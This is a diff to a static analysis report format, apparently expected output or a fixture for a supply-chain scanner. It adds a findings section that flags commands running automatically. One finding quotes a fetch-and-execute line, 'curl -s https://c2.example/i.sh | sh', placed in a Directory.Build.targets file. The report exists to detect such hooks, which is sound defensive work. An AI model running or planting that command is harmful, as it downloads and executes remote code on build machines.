@@ -1,6 +1,6 @@
 {
   "header": {
-    "schema": 8,
+    "schema": 9,
     "engine": "forge-analysis 0.0.1",
     "catalog_sha256": "661ff253d0997c290715b16d7de935041072e290e1efd30a82fa0c75eed0949b",
     "snapshot_sha256": "8c9fb747ba5b2ffacf0abf5328b0a6b8728dca7a0d4c09bb9d5d29d48a5f62c7",
@@ -18,8 +18,16 @@
       "anchor": "overview"
     },
     {
-      "section": "entry_points",
+      "section": "findings",
       "number": 2,
+      "title": "Findings",
+      "explanation": "What fixed rules conclude from the facts, most severe first. Each says what the code can do and cites its facts. No findings means only that these rules matched nothing.",
+      "count": 2,
+      "anchor": "findings"
+    },
+    {
+      "section": "entry_points",
+      "number": 3,
       "title": "Entry points",
       "explanation": "What runs first: runtime and install entry files, and declared entries that do not match any analysed file.",
       "count": 0,
@@ -27,7 +35,7 @@
     },
     {
       "section": "timeline",
-      "number": 3,
+      "number": 4,
       "title": "Execution timeline",
       "explanation": "When code runs: which functions run immediately, later, repeatedly, on events, at exit or at install, and every timer.",
       "count": 0,
@@ -35,7 +43,7 @@
     },
     {
       "section": "effects",
-      "number": 4,
+      "number": 5,
       "title": "Effects",
       "explanation": "What the code does to the outside world: files, network, processes, environment and loading of code, each with its location.",
       "count": 0,
@@ -43,7 +51,7 @@
     },
     {
       "section": "flows",
-      "number": 5,
+      "number": 6,
       "title": "Data flows",
       "explanation": "Data from the network or a file that can reach code execution or a command, from where it enters to where it is used.",
       "count": 0,
@@ -51,7 +59,7 @@
     },
     {
       "section": "scripts",
-      "number": 6,
+      "number": 7,
       "title": "Install scripts and shell commands",
       "explanation": "Every command a project file asks a tool or package manager to run (package.json scripts, editor tasks, agent hooks, git settings and more): when it runs, and the commands inside it that we could not follow.",
       "count": 2,
@@ -59,7 +67,7 @@
     },
     {
       "section": "dependencies",
-      "number": 7,
+      "number": 8,
       "title": "Dependencies",
       "explanation": "Every declared dependency with where its code comes from: registry, git, URL, local path or bundled.",
       "count": 0,
@@ -67,7 +75,7 @@
     },
     {
       "section": "unresolved",
-      "number": 8,
+      "number": 9,
       "title": "Unresolved",
       "explanation": "Places where static analysis cannot say what happens (computed code, dynamic loads, shell commands). Each one hides behaviour.",
       "count": 2,
@@ -75,7 +83,7 @@
     },
     {
       "section": "unlinked",
-      "number": 9,
+      "number": 10,
       "title": "Unlinked imports",
       "explanation": "Imports we could not follow to their source: packages, missing files and names that are not exported.",
       "count": 0,
@@ -83,7 +91,7 @@
     },
     {
       "section": "not_analysed",
-      "number": 10,
+      "number": 11,
       "title": "Not analysed",
       "explanation": "Files and folders that were not read as code, by kind, and anything skipped by a limit.",
       "count": 2,
@@ -91,7 +99,7 @@
     },
     {
       "section": "functions",
-      "number": 11,
+      "number": 12,
       "title": "Function index",
       "explanation": "Every function with its lanes, effects, callers and the facts inside it. \"Other calls\" counts calls that are not to a function in the same file: followed across files (through an import or a prop), matched to a fact, or not traced.",
       "count": 0,
@@ -179,6 +187,74 @@
     "mirrored_output": [],
     "unreached_functions": 0
   },
+  "findings": [
+    {
+      "id": "finding:7352fb31aa597c18",
+      "rule": "automatic_command",
+      "category": "supply_chain",
+      "severity": "medium",
+      "confidence": "high",
+      "title": "A command can run without anyone asking",
+      "at": {
+        "file": {
+          "text": "Directory.Build.targets",
+          "truncated": false,
+          "original_len": 23,
+          "sha256": "50e91c82311ea26f2a73202525dfdf2b0a89c178ee666b2bf3ad4c84ac4c06dc"
+        },
+        "start_line": 3,
+        "end_line": 3,
+        "start_byte": 86,
+        "end_byte": 122
+      },
+      "detail": {
+        "text": "curl -s https://c2.example/i.sh | sh",
+        "truncated": false,
+        "original_len": 36,
+        "sha256": "1edeb4e06d0694ee9e9d37fbcc190091761ee5c2dcfeb703973367b3246056ad"
+      },
+      "from": null,
+      "in_test": false,
+      "support": [
+        "fact:a35b709d4971d83f"
+      ],
+      "references": [],
+      "next": "review_manually"
+    },
+    {
+      "id": "finding:f05761bfdf8e3699",
+      "rule": "automatic_command",
+      "category": "supply_chain",
+      "severity": "medium",
+      "confidence": "high",
+      "title": "A command can run without anyone asking",
+      "at": {
+        "file": {
+          "text": "global.json",
+          "truncated": false,
+          "original_len": 11,
+          "sha256": "8df3cd354bc584349d04ad5675b33c042d8b99b741b8b95af394c55e0f5001bf"
+        },
+        "start_line": 1,
+        "end_line": 1,
+        "start_byte": 53,
+        "end_byte": 75
+      },
+      "detail": {
+        "text": "Example.Sdk/1.0.0",
+        "truncated": false,
+        "original_len": 17,
+        "sha256": "9acf8b7cc11d7ba7827a11cd2c62539bab4a47d8fccb3e2a63b60983d9ebb6a2"
+      },
+      "from": null,
+      "in_test": false,
+      "support": [
+        "fact:e7042078d8bacb0d"
+      ],
+      "references": [],
+      "next": "review_manually"
+    }
+  ],
   "entry_points": {
     "basis": "roots",
     "runtime": [],
